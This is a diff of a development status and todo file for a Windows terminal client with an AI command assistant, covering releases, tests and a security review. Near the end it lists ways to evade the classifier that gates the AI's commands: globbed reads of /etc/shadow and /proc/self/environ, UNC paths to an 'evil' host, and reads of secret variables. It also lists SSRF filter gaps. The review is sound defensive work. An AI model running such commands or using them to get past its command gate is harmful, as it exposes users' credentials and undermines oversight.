@@ -4,16 +4,16 @@
 landed at v1.0.92/v1.0.96 (see "Todo" below for what's
 shipped since — approval-card fixes, prompt-gated dispatch, four-level auto
 approve, markdown tables, role colour, smart scrolling, and pending command
-batches). Native suite: **4,673 tests**, 0 failures, 3 skipped (hosted `Native tests`, real
-libssh2, PR #122's head, 2026-11-28; 4,632 with the libssh2 stub on `automaton`;
-`wintest` 257 run, 0 failed, 6 skipped under Wine). Integration suite (`tests/integration/Run-Integration.ps1`): twelve case files
+batches). Native suite: **5,159 tests**, 0 failures, 3 skipped (hosted `Native tests`, real
+libssh2, PR #138's head, 2026-12-05; 5,117 with the libssh2 stub on `automaton`;
+`wintest` 312 run, 0 failed, 8 skipped under Wine). Integration suite (`tests/integration/Run-Integration.ps1`): twelve case files
 (`cases\10-terminal` … `97-voice`, `85-telnet` new in PR #81), 94 registered cases
 (the README's case tables and the telnet file), manual only since 2026-09-15, DPI-aware since
 PR #71; `ui_gallery` captures 24 `--ui-demo` states x 4 themes = 96 images. Next action is sub-project 3 (main window
 chrome: single toolbar replacing the menu bar, tab strip, status). Resume
 from "Todo" below.
 
-Branch: `main` — the redesign branch `ui-polish` was renamed to `main` on 2026-09-07 (the pre-redesign main was kept as branch `v1.0.76`). Now at v1.3.2 (2026-11-28).
+Branch: `main` — the redesign branch `ui-polish` was renamed to `main` on 2026-09-07 (the pre-redesign main was kept as branch `v1.0.76`). Now at v1.3.14 (2026-12-05), released as v1.3.14 the same day (the first release since v1.1.21).
 
 ## Decisions so far
 
@@ -521,7 +521,7 @@ Done, in order (details in the commit messages and the specs named):
   a stream posting during the AI panel's destruction no longer leaks its payload (f2cb01d:
   a failed post frees its payload, and `WM_DESTROY` drains the queued stream messages);
   the integration suite's case count corrected from 84 to 94 (counted from the cases).
-- v1.3.5 (PR pending; combined close-out of five reviewed branches, hand checks in
+- v1.3.5 (PR #129, c58a668; combined close-out of five reviewed branches, hand checks in
   `docs/test-log/v1.3.5-*.md`): the AI panel shows an I-beam over text, a stopped reply keeps
   its partial text and no longer leaves two user turns in a row, NX-OS and ASA `do CMD` have
   their own tables, a sensitive row is in `--ui-demo`, class reasons are full phrases, and
@@ -531,7 +531,7 @@ Done, in order (details in the commit messages and the specs named):
   Ctrl+Shift+Tab and Ctrl+0, and the main-window chords forwarded from the AI panel; Settings
   has a Tab order, F1 help, `WM_DPICHANGED`, `WM_GETMINMAXINFO`, no Debugging overflow and
   help tips in the profile editor. Approve/deny keys were decided against on 2026-11-28.
-- v1.3.7 (PR pending; second combined close-out build of 2026-11-28, hand checks in
+- v1.3.7 (PR #130, 6759d7a; v1.3.6 was the first push, rebuilt after CodeQL; second combined close-out build of 2026-11-28, hand checks in
   `docs/test-log/v1.3.7-*.md`): Alt+drag block selection; `ESC c` is a full reset; EL, ED,
   ECH, DCH and ICH keep `TermRow.len` right, with the reflow rule for a row followed by a
   continuation; the Session Manager's empty list shows its hint; `web_search` URL-encodes its
@@ -541,12 +541,43 @@ Done, in order (details in the commit messages and the specs named):
   clearer redirect reason, and a one-line triple-backtick span in a list item no longer
   opens a fence. New setting "Mute the microphone while a reply is spoken" (the maintainer's
   request of 2026-11-28, a fallback for PCs where echo cancellation does not work).
-- Read aloud, v1.3.8 (PR pending; spec `2026-11-28-voice-read-aloud-design.md`, plan
+- Read aloud, v1.3.8 (PR #131, ffad951; spec `2026-11-28-voice-read-aloud-design.md`, plan
   `docs/superpowers/plans/2026-11-28-voice-read-aloud.md`, hand checks in
   `docs/test-log/v1.3.8-voice-read-aloud.md`): in Dictation mode each finished AI reply gets one
   speaker button under its last text row; it reads the whole turn aloud with the Windows voice
   or AI speech, shows an accent Stop while it runs, and stops on dictation, Escape in the panel,
   a tab or chat change, Settings changes, Play sample or a session lock.
+
+- Merge record, 2026-11-28 to 2026-12-05 (the 2026-12-05 retrospective): process and tests,
+  PRs #124 (retrospective, fc14c9e), #125 (merge when ready and the test log, b562e0c), #127
+  (R3, R4, R7, `vcpkg.json`, the runner installer removed, 37e56d9), #128 (vim, htop and less
+  replayed against tmux, ecf2950), #136 (v1.3.11's Windows checks: 15 passed, 3 not run,
+  b653373; the `v1.3.11` backup branch), #137 (the test log lists only what automation cannot
+  reach, 2de38cd).
+- v1.3.3 (PR #123, ed946f1): terminal escapes and underline from the todo list; tab stops,
+  wrap and the alternate screen are portable and tested, the underline is Win32 drawing.
+- v1.3.4 (PR #126, b36c2fe): session I/O fixes: a paced paste no longer glues the next line
+  onto a cut-off one, a resize during a pending pty request is kept, `test_ai_netcancel_win.c`
+  joins `WIN_ONLY_TESTS`. Hand checks in `docs/test-log/v1.3.4-session-io.md`.
+- v1.3.9 (PR #133, a36ee1c): a CSI sequence with a `<`, `=` or `>` prefix or an intermediate
+  byte is consumed whole. Closed through use 2026-12-05.
+- v1.3.10 (PR #134, 2f38893): Backspace sends DEL (0x7F) over SSH and telnet. Closed through
+  use 2026-12-05.
+- v1.3.11 (PR #135, 474de76): mouse reporting to programs that ask for it (X10, normal,
+  button and any-motion; SGR, UTF-8 and urxvt encodings; the wheel in less and man); Shift
+  keeps the mouse for Nutshell. Spec `2026-12-04-mouse-reporting-design.md`.
+- v1.3.12 (PR #139, 3e681cb): Onyx Light and Moss & Mist get a designed 16-colour palette;
+  colours 16-255 stay as they were.
+- v1.3.13 (PR #140, 289f5ca): top-anchored reflow for ConPTY far ends (local shells, OpenSSH
+  for Windows), a per-profile Resize setting (Auto, Off, On), resizes throttled to one per
+  100 ms. Spec `2026-12-05-conpty-anchor-design.md`.
+- v1.3.14 (PR #138, ce84b54): SSH writes go through a send queue (a stall dot on the tab, a
+  16 MB paste cap); a dead channel ends the session at once; the parser is reset before
+  Nutshell's own lines; "Let clear erase the scrollback" setting; C0, ESC, CAN and SUB inside
+  a CSI; DCS, APC, PM and SOS swallowed; OSC 10/11 answered; blink at 1 Hz; the caption shows
+  the program's title. Hand checks in `docs/test-log/v1.3.14-terminal-ssh-fixes.md`. Tagged
+  and released as v1.3.14 on 2026-12-05 (`release.yml` green, `nutshell.exe.sha256`
+  published for the first time).
 
 Open, in priority order:
 - [ ] **Windows hand checks never recorded as run** (2026-11-12 retrospective, F1). Each PR
@@ -671,7 +702,7 @@ Open, in priority order:
       not-recognised hint shows and the old language is kept. (ar) The Voice page at 125 %
       and 200 %: every row reachable by scrolling, nothing overlapping. (as) The harness
       `ui_gallery` case (30-ui-demo.ps1, with the new header-status state) has not been run.
-- [ ] Voice follow-up (final review, 2026-11-24, M3): after a device-change restart of
+- [x] Voice follow-up (final review, 2026-11-24, M3) (small batch 2026-12-05): after a device-change restart of
       Test, a stale VAE_DEVICE_LOST or level from the old capture can stop or blip the new
       one; fix: a capture generation in VaCmd echoed in VAM_LEVEL and VAM_ERROR.
 - [ ] Voice follow-up (final review, 2026-11-24, M5): a 1.2.93 exe reading a 1.2.94 config
@@ -686,8 +717,9 @@ Open, in priority order:
 - [ ] Review the AI panel's header status (feat/voice-improvements, v1.2.94) at a later date:
       it works, but the maintainer does not like it (2026-11-24). Design to be revisited; no
       direction given yet.
-- [ ] Settings > Voice: the Push-to-talk key dropdown needs an "Other..." choice in the same
-      style as the Language dropdown (maintainer, 2026-11-24): pick Other..., a box with a cue
+- [x] Settings > Voice: the Push-to-talk key dropdown needs an "Other..." choice in the same
+      style as the Language dropdown (maintainer, 2026-11-24) (small batch 2026-12-05; Other takes
+      a typed key name: F1-F24 less F10, Pause, Scroll Lock, Insert; stored as the key name): pick Other..., a box with a cue
       for the expected format, a hover tooltip saying how to use it, and a not-recognised hint
       that keeps the old key.
 - [ ] Windows hand check: Extended thinking mode (25 lines) streams, follows the tail,
@@ -893,7 +925,7 @@ Open, in priority order:
       reply gives "AI speech is off for this conversation: unsupported audio format" (before
       v1.3.1 every reply failed in passing). That is the capture's question (R25) answered by
       ear: report it and the fix is the `pcm` path.
-- [ ] Follow-ups from the final review of AI speech, not built:
+- [x] Follow-ups from the final review of AI speech (small batch 2026-12-05):
       The typed-key decision in `src/ui/settings.c` (`voice_tts_key_touched`,
       `voice_tts_key_bound`, the reset in `voice_page_read`) has no test; move it to a pure
       function in `src/core/voice_aispeech.c`.
@@ -944,7 +976,8 @@ Open, in priority order:
       two nested ones (e.g. two tabs failing at once). Also: a notice raised while the main
       window is minimized appears centred on its restored position, with a taskbar on the
       top or left edge.
-- [ ] OpenAI's batch speech-to-text models `gpt-4o-mini-transcribe` (the default,
+- [x] (done, small batch 2026-12-05: `gpt-transcribe` is the default, the retired names are
+      dropped from the list and map to it on load and at resolve) OpenAI's batch speech-to-text models `gpt-4o-mini-transcribe` (the default,
       `src/core/voice_stt.c:14`), `gpt-4o-transcribe`, `whisper-1` and `-diarize` shut down on
       2027-02-26, replaced by `gpt-transcribe` or `gpt-live-transcribe`; the
       `-2025-03-20` snapshot shuts down on 2027-01-20. Source:
@@ -964,6 +997,13 @@ Open, in priority order:
       "up to 5 s per write" is wrong.
 - [ ] The AI assistant cannot run queued commands while the session is inside tmux; they
       run only after tmux is closed (maintainer, 2026-11-25, *reported*, not investigated).
+- [ ] The AI assistant changes Nutshell's own settings when asked (maintainer, 2026-12-05: "i want AI
+      to be able to control its own settings in nutshell. if a person asks for a change to how
+      nutshell operates it should be enacted upon"). A new tool that reads and writes the
+      settings, applied at once as Settings > Save does. Needs its own spec first: which settings
+      it may touch, and the guardrails for the ones that widen what the AI may do (the approval
+      level, Auto-approve, the full-screen typing switch, keys and endpoints), which should need
+      the user's confirmation in the panel rather than the model's word alone.
 - [ ] AI panel: find a way to stop the conversation becoming full (maintainer, 2026-11-25,
       with a screenshot: "[conversation full: 1 tool call(s) not run; start a New Chat]" at
       23.8k of 1000k tokens, mid-task, the model's last tool call dropped). The limit is the
@@ -1003,11 +1043,12 @@ Open, in priority order:
       `term->title` and nothing reads it, so it is never shown (a tab title or the window
       caption could).
 - [ ] Settings follow-ups (PR #93 and its spec's non-goals): a generated README settings
-      block (*reported*); the automatic log opened at connect (`open_session_log`) still
-      fails silently (Start Logging tells the user since v1.3.4); Enter and Escape do not
-      act as OK and Cancel in Settings; the main window's `ns_font_flush` on its own
-      `WM_DPICHANGED` can delete fonts an open dialog still holds (found in the v1.3.5
-      review, not fixed).
+      block (*reported*); ~~the automatic log opened at connect (`open_session_log`) still
+      fails silently~~ done (small batch 2026-12-05: a line on the tab's screen and a debug
+      log entry); ~~Enter and Escape do not act as OK and Cancel in Settings~~ done (small
+      batch 2026-12-05); ~~the main window's `ns_font_flush` on its own `WM_DPICHANGED`
+      can delete fonts an open dialog still holds~~ done (small batch 2026-12-05: the
+      flush is gone, the cache is per DPI).
 - [ ] Other, from the PR #94 session (*reported*): resize cost with a full history (PR #93
       measured 14 ms at 10,000 lines and 66 ms at 50,000 for 200 columns); a user-supplied
       issue log can hold a typed secret, so `term.rx`/`term.key` payloads are never printed
@@ -1018,12 +1059,14 @@ Open, in priority order:
       the UI thread or make them non-blocking with a queue. Also from #79 (*reported*): a
       "Mark Issue Ctrl+Shift+M" tooltip drawn over terminal row 2 in the maintainer's
       screenshot, not investigated.
+- [ ] Rebuild the vcpkg OpenSSL with no-autoload-config no-engine (security review 2026-12-05 H3; the startup call is the interim fix).
 - [ ] Telnet has no stall warning (v1.3.14: its output queue is NULL in `SessionIo`, so the tab dot never warns on a stalled telnet peer; the SSH send queue does).
 - [ ] The local shell's pipe write (`local_pty_write`) is blocking and can stall the UI thread when the child stops reading (found in the v1.3.14 plan; not reproduced).
 - [ ] Telnet follow-ups (PR #81): `tests/integration/cases/85-telnet.ps1` (five cases) has
       never been parsed or run -- no `pwsh` on `automaton`, so the Windows box is the first
       place it can run (`-Only telnet_autologin_never_logs_password,...`); a stray `IAC SB`
-      with no `IAC SE` swallows later output (PuTTY does the same); the minor test gaps in
+      with no `IAC SE` swallows later output (PuTTY does the same) -- DONE: abandoned
+      after `TN_SB_LIMIT` bytes (small batch 2026-12-05); the minor test gaps in
       #81's final review. From PR #80: no Wine test separates "mask after every edit
       message" from a message whitelist.
 - [x] SSH agent / Pageant authentication: declined by the maintainer on 2026-12-05 ("remove
@@ -1057,13 +1100,18 @@ Open, in priority order:
       PR #101's `extended_box` and `mode_change_holds_reader_place`, and
       `test_settings_label_win_labels_fit_column`) have no recorded run on Windows, only
       under Wine.
-- [ ] No release since v1.1.21 (2026-09-14); `main` is at v1.3.2, which adds telnet, the
-      password eye, keyboard-interactive auth, the tool gate, `run_command`, the Thinking
-      row modes (four since PR #101), the AI switch, the notice dialog and voice (dictation,
-      conversation mode, AI speech) since then.
-      The first tag will also be the first run of `release.yml`'s `.sha256` step (PR #87).
-      Tagging is the maintainer's call (`feature-workflow` step 10), best after the Windows
-      checks in the first item.
+- [x] ~~No release since v1.1.21~~ DONE: v1.3.14 tagged at ce84b54 and released on
+      2026-12-05 on the maintainer's word; `release.yml` passed and published
+      `nutshell.exe` with `nutshell.exe.sha256` (PR #87's step, first run).
+- [ ] Harness work found unrun at the 2026-12-05 retrospective (no `pwsh` on `automaton`):
+      no case was written for the chords added in v1.3.5 (Ctrl+Tab, Ctrl+Shift+Tab, Ctrl+0,
+      the main-window chords forwarded from the AI panel; PR #129); PR #140's new cases
+      `local_resize_keeps_history`, `ssh_anchor_follows_profile` and
+      `ssh_anchor_follows_profile_on` have never been parsed or run.
+- [ ] `mingw32-make test` on the Windows box for v1.3.14 (PR #138 asked for it: MSYS2's
+      newer gcc warns where the cross-compiler does not, e.g. `-Wformat-truncation`).
+- [ ] Mouse reporting: a drag past column 223 (the X10 encoding's limit) was accepted
+      untested by the maintainer (PR #136).
 - [ ] AI panel: commands of a **finished** batch have no details popup and no copy icon
       after a session switch. `cmd_batch_remove` drops the batch, so `chat_rebuild_display`
       shows them only as inline `[EXEC]` segments of the AI text. Either keep finished
@@ -1134,7 +1182,8 @@ Open, in priority order:
       reply or the 300 ms after it is lost, and a key press just after that ends the
       conversation instead of interrupting; the Wine harness's source list
       (`WIN_TEST_SRCS`) must gain every new `src/core` file a harness-linked `src/ui` file
-      calls, and nothing checks that before the build.
+      calls -- DONE: `test_win_test_srcs_cover_ui_includes` checks the includes (small batch
+      2026-12-05).
 - [ ] v1.2.15 review follow-ups: a local custom command that is an SSH client to a
       device (`ssh.exe`, plink) is locked to the unresolved ruleset, which is looser
       than device rulesets -- keep detecting on strict-locked sessions and add a
@@ -1158,8 +1207,8 @@ Open, in priority order:
       panel's active ones, and the switch to stop cancelling. Own spec first.
 - [ ] AI command origin marker (external reviewer, 2026-09-25): a bar in the terminal's
       left margin on rows carrying an AI-dispatched command, stamped at write time —
-      spec `2026-09-25-ai-command-origin-marker-design.md` (DRAFT, critique and seven
-      open questions before implementation; ConPTY repaint behaviour to measure first).
+      spec `2026-12-05-ai-command-marker-design.md` (DRAFT, the seven questions decided
+      unattended on 2026-12-05 and awaiting approval; replaces the 2026-09-25 draft).
 - [ ] `md_render.c` renders at raw 96-DPI pixels — fold into sub-project 3.
 - [ ] Sub-project 3 (main window chrome): spec first, mockups before choosing, as with
       sub-project 2.
@@ -1191,12 +1240,13 @@ Open, in priority order:
       idea of the cursor column. Pre-existing; needs a width table and two-cell rendering.
 - [ ] v1.3.5 follow-ups (combined close-out build of 2026-11-28; hand checks in
       `docs/test-log/v1.3.5-*.md`): an empty key path makes the SSH login ask for a
-      passphrase and report "Wrong passphrase for ." (found in the Settings review, in the
-      connect code, not fixed); a tool round sent as text followed by a typed message still
+      passphrase and report "Wrong passphrase for ." (found in the Settings review; FIXED in the
+      small batch 2026-12-05: a blank key path skips the publickey step, `ssh_auth_key_file_given`); a tool round sent as text followed by a typed message still
       gives two user turns in a row (older than v1.3.5); the I-beam's drag case probably
       never runs while the mouse is captured; tests that write fixed file names under the
       shared temp directory collide when several worktrees test at once (give each run its
-      own directory).
+      own directory) -- DONE: `TEST_TMP(name)` adds a per-process prefix (small batch
+      2026-12-05).
 - [x] Closed in v1.3.14 (C0, ESC, CAN and SUB inside a CSI; DCS, APC, PM and SOS strings): parser gaps found in the review of PR #133 (v1.3.9, prefixed CSI sequences; hand
       checks closed 2026-12-05, `docs/test-log/done/v1.3.9-csi-prefix.md`), all older than it: a C0 byte, ESC,
       CAN or SUB inside a CSI is dropped (xterm runs the C0, restarts on ESC, cancels on
@@ -1204,7 +1254,22 @@ Open, in priority order:
       there is no string state for DCS, APC, PM or SOS and only `( ) * + #`
       take a following byte after ESC, so an XTGETTCAP or kitty-graphics query prints
       its payload.
-- [ ] Mouse reporting (v1.3.11, PR #135; hand checks passed on Windows 2026-12-05, `docs/test-log/done/v1.3.11-mouse-reporting.md`, the local shell included; the `91-mouse.ps1` harness cases have never run), follow-ups from the reviews: the wheel on a dead tab still on the alternate screen sends arrow keys to the closed connection (no regression: it did nothing before); `alt_tap_mouse_press` is not called for a reported `WM_RBUTTONDBLCLK`; a clamped release stores the unclamped `last_col`; the build/route/report block repeats in five handlers (a helper would do); `hwheel_accum` is not per session; the splitter's `SetCapture` is unguarded; a colon sub-parameter in a private-mode request is applied as its own mode; test gaps (two held buttons in motion, default-encoding modifier release and motion, utf8/urxvt cleared by ESC c, `Terminal.mouse` after `term_init`, a mislabelled Shift test); the ConPTY probe's digit accumulator can overflow on absurd input; `91-mouse.ps1` case (c) needs a positive click after the Shift click, (b) exactly-once checks.
+- [ ] AI assistant batch follow-ups (final review of 2026-12-05; hand checks in `docs/test-log/v1.3.16-ai-assistant-batch.md`):
+      (a) finished `web_fetch` cards do not replay for the displayed session when the reply ends
+      in text (`ai_chat.c` takes the stream's conversation only for a background session or a
+      `run_command` handoff, so `chat_rebuild_replay` never sees the call id); fixing it changes
+      what the model is sent on later turns, so it needs the maintainer's design call.
+      (b) Tool cards are keyed by the raw provider call id, not the stored turn's id
+      (`ai_chat_stream.c`, `make_ids_unique` in `ai_agentic.c`): an empty id gets no record, a
+      reused id replays the newest record for every occurrence; fix together with the orphan
+      records left after Stop, an error or Retry (parked Task 10 Minors 1 and 2).
+      (c) Dragging inside a long Thinking box re-wraps the whole text per mouse move
+      (`clv_drag_think_scroll` to `clv_think_body`): cache the body rect and full height from the
+      last paint, and fold in Task 7 Minor 6 (`clv_think_body` duplicates the wheel geometry).
+      (d) `AiMessage` still holds 16 KB inline per slot; a heap-content refactor (parked Task 1
+      Minor 6). (e) Inside tmux `run_command`'s capture on the alternate screen returns the whole
+      visible screen (status bar, other panes, only the last screenful of a long output).
+- [ ] Mouse reporting (v1.3.11, PR #135; hand checks passed on Windows 2026-12-05, `docs/test-log/done/v1.3.11-mouse-reporting.md`, the local shell included; the `91-mouse.ps1` harness cases have never run), follow-ups from the reviews: ~~the wheel on a dead tab ... sends arrow keys~~, ~~`alt_tap_mouse_press` not called for `WM_RBUTTONDBLCLK`~~, ~~a clamped release stores the unclamped `last_col`~~, ~~`hwheel_accum` not per session~~, ~~the splitter's `SetCapture` unguarded~~ all done (small batch 2026-12-05); still open: the build/route/report block repeats in five handlers (a helper would do); a colon sub-parameter in a private-mode request is applied as its own mode; ~~test gaps (two held buttons in motion, default-encoding modifier release and motion, utf8/urxvt cleared by ESC c, `Terminal.mouse` after `term_init`, a mislabelled Shift test)~~ done (small batch 2026-12-05); the ConPTY probe's digit accumulator can overflow on absurd input; `91-mouse.ps1` case (c) needs a positive click after the Shift click, (b) exactly-once checks.
 - [ ] Security review of 2026-12-05, remaining items (H1, H2 and M4 are fixed on `fix/classifier-security`; H3 openssl.cnf and H7/H8 window messages are tracked in the review report on the maintainer's machine, `~/nutshell-security-review-2026-12-05.md`): **M1** a crafted `nutshell.config` runs a custom-shell profile at launch (auto-connect, no prompt) and can set UNC log directories and custom AI/STT/TTS URLs, so ask once for a config not seen on this machine; **M2** the `web_fetch` filter (`net_guard.c`) misses 100.64.0.0/10, NAT64 64:ff9b::/96 and 6to4 with an internal IPv4, fec0::/10, multicast, 255.255.255.255, 192.0.0.0/24, 198.18.0.0/15, and rebinding or proxy-side resolution: refuse them, decode the embedded IPv4, check `WINHTTP_OPTION_CONNECTION_INFO` after the response and fail closed; **M3** `web_search` is `TOOL_SAFE` and runs with no approval at any policy, and a custom search URL may be `http://` (make it `TOOL_UNKNOWN` or warn); **L1** custom window messages trust ids and pointers from the queue; **L2** `read_debug_log` is `TOOL_SAFE` and reads every session's log; **L3** the manifest has no `trustInfo`/`requestedExecutionLevel`; **L4** the shipped binary's hardening flags; **L5** libssh2's default algorithm lists include legacy choices; **L6** `release.yml` interpolates `${{ github.ref_name }}` into a `run:` script; **L7** the `web_fetch` approval row hides the query string; **L8** a REPL prompt ending in `>`, `$`, `#` or `%` counts as a shell prompt, so a queued command can be typed into a REPL.
 - [x] Classifier, Windows remote forms (fable review 2 of 2026-12-05, Important 10): closed by the maintainer's ruling of 2026-12-05 that reading over the network is a read (`wmic /node:`, `schtasks /s`, `Enter-PSSession` and the like carry no network marker; there is none any more). Only a UNC path keeps the marker, because Windows sends the user's NTLM hash to the host it names.
 - [ ] Classifier, deferred from fable review 5 of 2026-12-05 (`.superpowers/sdd/2026-12-05-classifier/fable-review-5.md`, gitignored, in the `fix/classifier-security` worktree on `automaton`; round 6 fixed its hang, the printf assignment and the fail-closed limits): **item 4** glob residue — a class split at `=` or `:` (`cat /etc/shado[w:]`, `cat /etc/[=s]hadow`, `cat /etc/shado[[:alpha:]]`, `cat .en[v=]`), a glob in both the parent and the leaf (`cat /e?c/shado?`, `cat /pro?/self/environ`), extglob (`cat /etc/@(shadow)`); **item 6** a UNC path in grep, rg or sed's pattern slot (`grep -ex //evil/share/f`, `grep --regexp=x \\evil\share\f`, `grep -f \\evil\share\f x`, `rg -f //evil/share/f x`, `sed --expression=p \\evil\share\f`); **Important** `type env:TOKEN` and `cat env:TOKEN` on the Unknown ruleset are READ unmarked (the env: rule covers ls/dir/gci/gi only), and `ps e`, `cat $HISTFILE`, `echo $MYSQL_PWD`, `echo $DATABASE_URL`, `cat $KUBECONFIG`, `kubectl get secrets.v1.` are unmarked.
